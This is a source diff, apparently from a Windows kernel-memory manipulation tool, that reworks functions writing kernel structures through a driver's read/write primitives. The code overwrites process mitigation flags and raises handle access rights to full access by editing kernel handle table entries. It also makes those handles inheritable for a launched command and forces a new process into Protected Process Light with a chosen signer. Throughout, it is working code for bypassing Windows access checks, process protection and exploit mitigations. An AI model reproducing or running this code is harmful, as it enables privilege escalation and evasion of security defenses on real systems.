+                printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress2);
+                printMitigationFlags(2, Buffer2);
+
+                Buffer1 = Buffer2 = PsNewMitigations;
+
+                if (TargetedFlags & PS_MITIGATION_FLAGS1) {
+                    printf_s("[+] Overwriting MitigationFlags1\r\n");
+                    bResult1 = KdupWriteEprocessField(Context, VirtualAddress1, sizeof(ULONG), Buffer1);
+                }
+                else {
+                    bResult1 = TRUE;
+                }
+
+                if (TargetedFlags & PS_MITIGATION_FLAGS2) {
+                    printf_s("[+] Overwriting MitigationFlags2\r\n");
+                    bResult2 = KdupWriteEprocessField(Context, VirtualAddress2, sizeof(ULONG), Buffer2);
+                }
+                else {
+                    bResult2 = TRUE;
+                }
+
+                if (bResult1 && bResult2) {
+                    printf_s("[+] Process object(s) modified\r\n");
+                    bResult = TRUE;
+
+                    ULONG verifyBuf1 = 0xDEADBEEF; // if DEADBEEF is in output, read failed, this is a sanity check
+                    if (KdupReadEprocessField(Context, VirtualAddress1, sizeof(ULONG), 0xDEADBEEF, &verifyBuf1)) {
+                        printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress1);
+                        printMitigationFlags(1, verifyBuf1);
+                    }
+
+                    ULONG verifyBuf2 = 0xDEADBEEF;
+                    if (KdupReadEprocessField(Context, VirtualAddress2, sizeof(ULONG), 0xDEADBEEF, &verifyBuf2)) {
+                        printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress2);
+                        printMitigationFlags(2, verifyBuf2);
+                    }
+
+                }
+                else {
+                    supPrintfEvent(kduEventError, "[!] Cannot modify process object\r\n");
+                }
+            }
+            else {
+                supPrintfEvent(kduEventError, "[!] Cannot read kernel memory\r\n");
+            }
         }
+
         NtClose(hProcess);
-    }
-    else {
-        supShowHardError("[!] Cannot open target process", ntStatus);
     }
 
     FUNCTION_LEAVE_MSG(__FUNCTION__);
 
-    return bResult1 && bResult2;
+    return bResult;
 }
 
 ULONG_PTR LookupHandleEntry(
@@ -721,9 +972,11 @@ ULONG_PTR LookupHandleEntry(
     ULONG_PTR Base;
     ULONG_PTR Index;
 
-    // get the redirection level and base address from the handle table
+    //
+    // Get the redirection level and base address from the handle table.
+    //
     if (!Context->Provider->Callbacks.ReadKernelVM(Context->DeviceHandle,
-        HANDLE_TABLE_OFFSET(HandleTable, offsets.HandleTableOffset),
+        PTR_AT_OFFSET(HandleTable, offsets.HandleTableOffset),
         &TableCode,
         sizeof(ULONG_PTR)))
     {
@@ -764,7 +1017,7 @@ ULONG_PTR LookupHandleEntry(
 
         if (!Context->Provider->Callbacks.ReadKernelVM(
             Context->DeviceHandle,
-            Base + ((Index >> 16) * sizeof(ULONG_PTR)),
+            Base + ((Index >> 17) * sizeof(ULONG_PTR)), //Matches the 8‑bit‑leaf / 9‑bit‑mid layout of Win10/11 x64 handle tables.
             &L1,
             sizeof(L1)))
         {
@@ -773,7 +1026,7 @@ ULONG_PTR LookupHandleEntry(
 
         if (!Context->Provider->Callbacks.ReadKernelVM(
             Context->DeviceHandle,
-            L1 + (((Index >> 8) & 0xFF) * sizeof(ULONG_PTR)),
+            L1 + (((Index >> 8) & 0x1FF) * sizeof(ULONG_PTR)), // Matches the 8‑bit‑leaf / 9‑bit‑mid layout of Win10/11 x64 handle tables.
             &L2,
             sizeof(L2)))
         {
@@ -794,6 +1047,7 @@ ULONG_PTR LookupHandleEntry(
 * Purpose:
 *
 * Modify an existing handle's access rights
+*
 */
 BOOL KDUControlHandleAccess(
     _In_ PKDU_CONTEXT Context,
@@ -802,75 +1056,72 @@ BOOL KDUControlHandleAccess(
     _In_ ACCESS_MASK NewAccessMask,
     _Inout_opt_ ULONG_PTR* ProcessHandleTable) // save process handle table for next handle manipulation
 {
-    BOOL       bResult = FALSE, bReusedTable = FALSE;
-    NTSTATUS   ntStatus;
+    BOOL       bResult = FALSE, bReusedTable = FALSE, bInitFailed = TRUE;
+    ULONG      accessWord;
     ULONG_PTR  ProcessObject = 0, HandleTable = 0, HandleEntry = 0;
     HANDLE     hProcess = NULL;
-    CLIENT_ID  clientId;
-    OBJECT_ATTRIBUTES obja;
     KDU_EPROCESS_OFFSETS offsets;
 
-    if (!KDUVerifyProviderCallbacksForPsPatch(Context)) {
-        supPrintfEvent(kduEventError,
-            "[!] Provider does not support required callbacks for handle access control\r\n");
-        return FALSE;
-    }
-
-    if (!KDUGetEprocessOffsets(Context->NtBuildNumber, &offsets) ||
-        offsets.ObjectTableOffset == 0)
-    {
-        supPrintfEvent(kduEventError,
-            "[!] Unsupported WinNT version\r\n");
-        return FALSE;
-    }
-
     FUNCTION_ENTER_MSG(__FUNCTION__);
-    InitializeObjectAttributes(&obja, NULL, 0, 0, 0);
-    clientId.UniqueProcess = (HANDLE)ProcessId;
-    clientId.UniqueThread = NULL;
 
-    // check if previous HandleTable can be user
+    RtlSecureZeroMemory(&offsets, sizeof(offsets));
+
+    do {
+        if (NewAccessMask & ~0x01FFFFFFUL) {
+            supPrintfEvent(kduEventError, "[!] Invalid handle access mask\r\n");
+            break;
+        }
+
+        if (!KDUVerifyProviderCallbacksForPsPatch(Context)) {
+            supPrintfEvent(kduEventError,
+                "[!] Provider does not support required callbacks for handle access control\r\n");
+            break;
+        }
+
+        if (!KDUGetEprocessOffsets(Context->NtBuildNumber, &offsets) ||
+            offsets.ObjectTableOffset == 0)
+        {
+            supPrintfEvent(kduEventError,
+                "[!] Unsupported WinNT version\r\n");
+            break;
+        }
+
+        bInitFailed = FALSE;
+
+    } while (FALSE);
+
+    if (bInitFailed) {
+        FUNCTION_LEAVE_MSG(__FUNCTION__);
+        return FALSE;
+    }
+
+    // check if previous HandleTable can be used again
     if (ProcessHandleTable != nullptr && *ProcessHandleTable != 0) {
         HandleTable = *ProcessHandleTable; // reusing table
         bReusedTable = TRUE;
     }
     else { // HandleTable of current process must be retrieved
-        ntStatus = NtOpenProcess(&hProcess, PROCESS_QUERY_LIMITED_INFORMATION,
-            &obja, &clientId);
+        if (KdupOpenProcessAndGetObject(ProcessId, &hProcess, &ProcessObject)) {
 
-        if (NT_SUCCESS(ntStatus)) {
-            printf_s("[+] Process with PID %llu opened (PROCESS_QUERY_LIMITED_INFORMATION)\r\n", ProcessId);
-            bResult = supQueryObjectFromHandle(hProcess, &ProcessObject);
-
-            if (bResult && (ProcessObject != 0)) {
-                printf_s("[+] Process object (EPROCESS) found, 0x%llX\r\n", ProcessObject);
-
-                // read the ObjectTable pointer from the EPROCESS structure
-                if (Context->Provider->Callbacks.ReadKernelVM(Context->DeviceHandle,
-                    EPROCESS_TO_OBJECTTABLE(ProcessObject, offsets.ObjectTableOffset),
-                    &HandleTable,
-                    sizeof(ULONG_PTR)))
-                {
-                    printf_s("[+] ObjectTable pointer read: 0x%llX", HandleTable);
-                    if (ProcessHandleTable != nullptr) {
-                        *ProcessHandleTable = HandleTable; // save HandleTable for next call
-                        printf_s(" and saved for next call");
-                    }
-                    printf_s("\r\n");
+            // read the ObjectTable pointer from the EPROCESS structure
+            if (Context->Provider->Callbacks.ReadKernelVM(Context->DeviceHandle,
+                PTR_AT_OFFSET(ProcessObject, offsets.ObjectTableOffset),
+                &HandleTable,
+                sizeof(ULONG_PTR)))
+            {
+                printf_s("[+] ObjectTable pointer read: 0x%llX", HandleTable);
+                if (ProcessHandleTable != nullptr) {
+                    *ProcessHandleTable = HandleTable; // save HandleTable for next call
+                    printf_s(" and saved for next call");
                 }
-                else {
-                    supPrintfEvent(kduEventError,
-                        "[!] Cannot read ObjectTable pointer\r\n");
-                }
+                printf_s("\r\n");
             }
             else {
                 supPrintfEvent(kduEventError,
-                    "[!] Cannot query process object\r\n");
+                    "[!] Cannot read ObjectTable pointer\r\n");
             }
+
             NtClose(hProcess);
-        }
-        else {
-            supShowHardError("[!] Cannot open target process", ntStatus);
         }
     }
 
@@ -895,11 +1146,14 @@ BOOL KDUControlHandleAccess(
             {
                 printf_s("[+] Current Handle access rights: 0x%lX\r\n", entry.GrantedAccess);
 
+                // only overwrite the 25-bit access mask
+                accessWord = (entry.GrantedAccess & ~0x01FFFFFFUL) | NewAccessMask;
+
                 // modify the access rights
                 bResult = Context->Provider->Callbacks.WriteKernelVM(
                     Context->DeviceHandle,
                     HandleEntry + offsetof(HANDLE_TABLE_ENTRY, GrantedAccess),
-                    &NewAccessMask,
+                    &accessWord,
                     sizeof(ULONG)
                 );
 
@@ -910,7 +1164,8 @@ BOOL KDUControlHandleAccess(
                         &entry,
                         sizeof(entry)))
                     {
-                        if ((entry.GrantedAccess & NewAccessMask) == NewAccessMask) {
+                        // compare the masked access bits only
+                        if ((entry.GrantedAccess & 0x01FFFFFFUL) == NewAccessMask) {
                             printf_s("[+] Verified: Handle access rights updated to 0x%lX.\r\n", entry.GrantedAccess);
                         }
                         else {
@@ -920,7 +1175,9 @@ BOOL KDUControlHandleAccess(
                         }
                     }
                     else {
-                        printf_s("[!] Warning: Failed to read back HandleTableEntry after modification, continuing...\r\n");
+                        bResult = FALSE;
+                        supPrintfEvent(kduEventError,
+                            "[!] Failed to read back HandleTableEntry after modification\r\n");
                     }
                 }
                 else {
@@ -938,12 +1195,26 @@ BOOL KDUControlHandleAccess(
                 "[!] Cannot read HandleTableEntry\r\n");
         }
     }
+    else {
+        supPrintfEvent(kduEventError,
+            "[!] HandleTable pointer is NULL\r\n");
+        return FALSE;
+    }
 
     FUNCTION_LEAVE_MSG(__FUNCTION__);
 
     return bResult;
 }
 
+/*
+*
+* KDUSetHandleInheritable
+*
+* Purpose:
+*
+* Marks an existing Windows handle as inheritable
+*
+*/
 BOOL KDUSetHandleInheritable(
     _In_ HANDLE hHandle)
 {
@@ -964,6 +1235,15 @@ BOOL KDUSetHandleInheritable(
     return TRUE;
 }
 
+/*
+*
+* KDUSetAccessRights
+*
+* Purpose:
+*
+* Orchestrator for the handle's access rights modification
+*
+*/
 BOOL KDUSetAccessRights(
     _In_ PKDU_CONTEXT Context,
     _In_ HANDLE hHandle,
@@ -984,7 +1264,7 @@ BOOL KDUSetAccessRights(
             printf_s("[-] Warning: Handle %p only has access rights: 0x%lX. Attempting to modify...\r\n", hHandle, pBasicInfo->GrantedAccess);
 
             // attempt to modify the handle's access rights using KDUControlHandleAccess
-            return KDUControlHandleAccess(Context, GetCurrentProcessId(), hHandle, PROCESS_ALL_ACCESS, ProcessHandleTable);
+            return KDUControlHandleAccess(Context, GetCurrentProcessId(), hHandle, accessMask, ProcessHandleTable);
         }
     }
     else {
@@ -996,83 +1276,98 @@ BOOL KDUSetAccessRights(
 BOOL KDUOpenAndPatchThreads(
     _In_ KDU_CONTEXT* Context,
     _In_ ULONG_PTR TargetProcessId,
-    _Inout_opt_ ULONG_PTR* ProcessHandleTable)
+    _Inout_opt_ ULONG_PTR* ProcessHandleTable,
+    _Outptr_result_buffer_all_maybenull_(*ThreadHandleCount) HANDLE** ThreadHandles,
+    _Out_ ULONG* ThreadHandleCount)
 {
+    DWORD_PTR targetTid;
+    ULONG threadCount = 0, err = 0;
+    HANDLE hThread;
+    HANDLE* handles = NULL;
+    PVOID procBuffer;
+    PSYSTEM_PROCESS_INFORMATION pCurrentProcess;
+    BOOL critError = FALSE;
 
-    // get SYSTEM_PROCESS_INFORMATION, contains threads per proc
-    PVOID procBuffer = supGetSystemInfo(SystemProcessInformation);
+    *ThreadHandles = NULL;
+    *ThreadHandleCount = 0;
+
+    procBuffer = supGetSystemInfo(SystemProcessInformation);
     if (!procBuffer) {
         supPrintfEvent(kduEventError, "Cannot allocate process list\r\n");
         return FALSE;
     }
 
     // traverse the system information structures to find TargetProcessId
-    PSYSTEM_PROCESS_INFORMATION pCurrentProcess = (PSYSTEM_PROCESS_INFORMATION)procBuffer;
-    int threadCount = 0;
-    int err = 0;
+    pCurrentProcess = (PSYSTEM_PROCESS_INFORMATION)procBuffer;
+    threadCount = 0;
+    err = 0;
 
     while (TRUE) {
         // check if this entry matches the target process
         if ((ULONG_PTR)pCurrentProcess->UniqueProcessId == TargetProcessId) {
             printf_s("[+] Found target process %llu, traversing its %lu threads...\r\n", TargetProcessId, pCurrentProcess->ThreadCount);
 
+            if (pCurrentProcess->ThreadCount != 0) {
+                handles = (HANDLE*)supHeapAlloc((SIZE_T)pCurrentProcess->ThreadCount * sizeof(HANDLE));
+                if (handles == NULL) {
+                    supPrintfEvent(kduEventError, "[!] Cannot allocate thread handle list\r\n");
+                    supHeapFree(procBuffer);
+                    return FALSE;
+                }
+            }
+
             // iterate through all threads of this process, open and patch them
             for (ULONG i = 0; i < pCurrentProcess->ThreadCount; i++) {
-                SYSTEM_THREAD_INFORMATION threadInfo = pCurrentProcess->Threads[i];
-                DWORD_PTR targetTid = (DWORD_PTR)threadInfo.ClientId.UniqueThread;
+                targetTid = (DWORD_PTR)pCurrentProcess->Threads[i].ClientId.UniqueThread;
 
-                HANDLE hThread = OpenThread(THREAD_ALL_ACCESS, FALSE, (DWORD)targetTid);
+                hThread = OpenThread(THREAD_ALL_ACCESS, FALSE, (DWORD)targetTid);
                 if (hThread == NULL) {
                     // first fallback: Query limited info
                     hThread = OpenThread(THREAD_QUERY_LIMITED_INFORMATION, FALSE, (DWORD)targetTid);
-
-                    if (hThread == NULL) {
-                        printf_s("[-] Target thread %llu cannot be opened via user-mode, fallback to KDUOpenProcess()\r\n", TargetProcessId);
-
-                        // second fallback: KDU Kernel-mode open (and hope the primitive does not break on threads)
-                        if (!KDUVerifyProviderCallbacksForOpenProcess(Context)) {
-                            printf_s("[-] Warning: Selected provider does not support arbitrary thread handle acquisition, skipping thread %lu.\r\n", (DWORD)targetTid);
-                            continue;
-                        }
-                        if (!KDUOpenProcess(Context, (HANDLE)TargetProcessId, THREAD_ALL_ACCESS, &hThread)) {
-                            printf_s("[-] Warning: Failed to open thread %lu via user- and kernel-mode, skipping.\r\n", (DWORD)targetTid);
-                            continue;
-                        }
-                    }
                 }
 
                 if (hThread == NULL) {
                     printf_s("[!] Failed to open thread with TID %lu. Error: %lu\r\n", (DWORD)targetTid, GetLastError());
+                    err++;
                     continue;
                 }
 
                 // finally patch the found thread
-                threadCount++;
-
                 if (KDUSetHandleInheritable(hThread)) {
                     if (KDUSetAccessRights(Context, hThread, THREAD_ALL_ACCESS, ProcessHandleTable)) {
                         printf_s("[+] Thread handle %p (TID: %lu) set to THREAD_ALL_ACCESS and inheritable.\r\n", hThread, (DWORD)targetTid);
+                        handles[threadCount++] = hThread;
                     }
                     else {
                         printf_s("[!] Failed to set thread handle %p to THREAD_ALL_ACCESS.\r\n", hThread);
+                        CloseHandle(hThread);
+                        critError = TRUE;
                         err++;
+                        break; // erroring on SetAccessRights sometimes creates a bsod when continung -> stop processing further threads
                     }
                 }
                 else {
                     printf_s("[!] Failed to set thread handle %p as inheritable.\r\n", hThread);
+                    CloseHandle(hThread);
                     err++;
                 }
             }
 
+            *ThreadHandles = handles;
+            *ThreadHandleCount = threadCount;
+
             // target process found and processed, returning from the function
             supHeapFree(procBuffer);
-            if (err > 0) {
+            if (critError) {
+                printf_s("[!] Critical error encountered while processing threads of process %llu. May missed some threads.\r\n", TargetProcessId);
+            }
+            else if (err > 0) {
                 printf_s("[-] Warning: Continuing despite having %i erroneous thread handle(s) out of %i in %llu.\r\n", err, threadCount, TargetProcessId);
             }
             else {
-                printf_s("[+] Success: Opened and patched all %i thread handle(s) in %llu.\r\n", threadCount, TargetProcessId);
+                printf_s("[+] Success: Opened and patched all %lu thread handle(s) in %llu.\r\n", threadCount, TargetProcessId);
             }
-            return TRUE;
+            return (err == 0 && !critError);
         }
 
         // move to the next process entry or exit if it's the last one
@@ -1102,18 +1397,23 @@ BOOL KDURunCommandInheritee(
     _In_ LPWSTR CommandLine,
     _In_ ULONG_PTR TargetProcessId,
     _In_ BOOL OpenThreads,
-    _In_ ULONG_PTR PPLLevel)
+    _In_ ULONG_PTR PPLsigner)
 {
+    BOOL processCreated;
+    ULONG createError;
+    ULONG threadHandleCount = 0;
+
     // try to open the target process directly with PROCESS_ALL_ACCESS
     HANDLE hTargetProc;
+    HANDLE* threadHandles = NULL;
 
     hTargetProc = OpenProcess(PROCESS_ALL_ACCESS, FALSE, (DWORD)TargetProcessId);
     if (hTargetProc == NULL) {
 
         // fallback to PROCESS_QUERY_LIMITED_INFORMATION
         hTargetProc = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, (DWORD)TargetProcessId);
-
         if (hTargetProc == NULL) {
+
             // fallback to KDUOpenProcess when user-mode cannot open target proc
             printf_s("[-] Target process %llu cannot be opened via user-mode, fallback to KDUOpenProcess()\r\n", TargetProcessId);
 
@@ -1139,6 +1439,7 @@ BOOL KDURunCommandInheritee(
     if (!KDUSetHandleInheritable(hTargetProc)) {
         supPrintfEvent(kduEventError,
             "[!] Not continuing due to failure in setting handle inheritance.\r\n");
+        CloseHandle(hTargetProc);
         return FALSE;
     }
 
@@ -1148,6 +1449,7 @@ BOOL KDURunCommandInheritee(
     if (!KDUSetAccessRights(Context, hTargetProc, PROCESS_ALL_ACCESS, &ProcessHandleTable)) {
         supPrintfEvent(kduEventError,
             "[!] Not continuing due to failure in setting handle access rights.\r\n");
+        CloseHandle(hTargetProc);
         return FALSE;
     }
 
@@ -1155,7 +1457,9 @@ BOOL KDURunCommandInheritee(
     if (OpenThreads) {
         printf_s("[+] Opening all threads of target process %llu...\r\n", TargetProcessId);
 
-        if (!KDUOpenAndPatchThreads(Context, TargetProcessId, &ProcessHandleTable)) {
+        if (!KDUOpenAndPatchThreads(Context, TargetProcessId, &ProcessHandleTable,
+            &threadHandles, &threadHandleCount))
+        {
             printf_s("[!] Continuing despite not being able to open and patch threads...\r\n");
         }
     }
@@ -1169,8 +1473,10 @@ BOOL KDURunCommandInheritee(
 
     // check if process can be started (no PPL) or created suspended to patch PPL
     DWORD creationOptions;
-    if (PPLLevel > 0) {
+    PS_PROTECTED_TYPE PPLtype = PsProtectedTypeNone;
+    if (PPLsigner > 0) {
         printf_s("[+] Creating suspended Process '%ws'\r\n", CommandLine);
+        PPLtype = PsProtectedTypeProtectedLight; // something kills the proc when signer > 0 but type = 0
         creationOptions = CREATE_SUSPENDED;
     }
     else {
@@ -1178,7 +1484,7 @@ BOOL KDURunCommandInheritee(
         creationOptions = NULL;
     }
 
-    if (!CreateProcess(
+    processCreated = CreateProcess(
         NULL,               // No module name (use command line)
         CommandLine,        // Command line
         NULL,               // Process handle not inheritable
@@ -1188,26 +1494,41 @@ BOOL KDURunCommandInheritee(
         NULL,               // Use parent's environment block
         NULL,               // Use parent's starting directory 
         &si,                // Pointer to STARTUPINFO structure
-        &pi))               // Pointer to PROCESS_INFORMATION structure
-    {
-        supShowWin32Error("[!] Failed to create process", GetLastError());
+        &pi);               // Pointer to PROCESS_INFORMATION structure
+
+    createError = processCreated ? ERROR_SUCCESS : GetLastError();
+    CloseHandle(hTargetProc);
+
+    if (threadHandles != NULL) {
+        for (ULONG i = 0; i < threadHandleCount; i++) {
+            CloseHandle(threadHandles[i]);
+        }
+#pragma warning(push)
+#pragma warning(suppress: 6001)
+        supHeapFree(threadHandles);
+#pragma warning(pop)
+    }
+
+    if (!processCreated) {
+        supShowWin32Error("[!] Failed to create process", createError);
         return FALSE;
     }
     printf_s("[+] Created Process with PID %lu\r\n", pi.dwProcessId);
 
-    if (PPLLevel >= 7) {
-        PPLLevel = 7;
-        printf_s("[!] Capped the PPL level at 7\r\n");
+    if (PPLsigner > PsProtectedSignerApp) {
+        PPLsigner = PsProtectedSignerApp;
+        printf_s("[!] Capped the PPL level at %llu\r\n", PPLsigner);
     }
 
-    // patch PPL and resume
-    if (PPLLevel > 0 and PPLLevel < 8) {
+    if (PPLsigner > 0) {
+        printf_s("[+] Attempting to set process as PPL with signer %llu and type %i\r\n", PPLsigner, PPLtype);
+        PROTECTION_INFO protInfo = {};
+        protInfo.ProtType = PPLProtection;
+        protInfo.Protection.PsProtection.Signer = (PS_PROTECTED_SIGNER)PPLsigner;
+        protInfo.Protection.PsProtection.Type = PPLtype;
 
-        DWORD dwThreadResumeCount = 0;
-        PS_PROTECTED_SIGNER signer = (PS_PROTECTED_SIGNER)PPLLevel;
-        PS_PROTECTED_TYPE type = PsProtectedTypeProtectedLight;
-
-        if (!KDUControlProcessProtections(Context, pi.dwProcessId, signer, type)) {
+        // patch PPL
+        if (!KDUControlProcessProtections(Context, pi.dwProcessId, &protInfo)) {
             supShowWin32Error("[!] Failed to set process as PPL", GetLastError());
             TerminateProcess(pi.hProcess, 0);
             CloseHandle(pi.hProcess);
@@ -1215,6 +1536,8 @@ BOOL KDURunCommandInheritee(
             return FALSE;
         }
 
+        // and resume process
+        DWORD dwThreadResumeCount = 0;
         dwThreadResumeCount = ResumeThread(pi.hThread);
         if (dwThreadResumeCount != 1) {
             supPrintfEvent(kduEventError,
@@ -1226,10 +1549,10 @@ BOOL KDURunCommandInheritee(
         }
     }
 
-    // Wait until child process exits.
+    // wait until child process exits
     WaitForSingleObject(pi.hProcess, INFINITE);
 
-    // Close process and thread handles.
+    // close process and thread handles
     CloseHandle(pi.hProcess);
     CloseHandle(pi.hThread);
 
